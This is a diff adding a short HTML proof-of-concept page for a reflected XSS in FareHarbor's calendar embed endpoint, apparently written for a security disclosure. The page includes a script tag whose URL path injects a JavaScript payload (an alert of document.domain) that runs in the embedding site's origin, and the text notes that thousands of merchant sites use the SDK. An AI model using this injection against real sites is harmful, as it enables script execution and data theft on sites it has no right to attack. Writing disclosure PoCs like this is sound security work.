@@ -1,0 +1,15 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>FareHarbor F-24 — Reflected XSS PoC</title>
+</head>
+<body>
+<h2>FareHarbor F-24 — Reflected XSS via path injection in <code>embedSrc</code></h2>
+<p>Endpoint: <code>https://fareharbor.com/embeds/script/integration-kit-with-ssr/calendar/x'-alert(document.domain)-'/items/413056/</code></p>
+<p>Expected: one alert showing the embedder origin (this page's <code>document.domain</code>). This proves that any HTML page including the FareHarbor SDK with attacker-influenced shortname/item-id executes attacker JS in that page's origin — the same execution model used by the ~22k merchant sites that embed the SDK.</p>
+<p>Direct navigation to the fareharbor.com URL does NOT execute (response is <code>Content-Type: text/javascript</code> + <code>X-Content-Type-Options: nosniff</code>); the bug requires <code>&lt;script src&gt;</code> embedding context, exactly as the SDK is designed to be loaded.</p>
+<hr>
+<script src="https://fareharbor.com/embeds/script/integration-kit-with-ssr/calendar/x'-alert(document.domain)-'/items/413056/"></script>
+</body>
+</html>
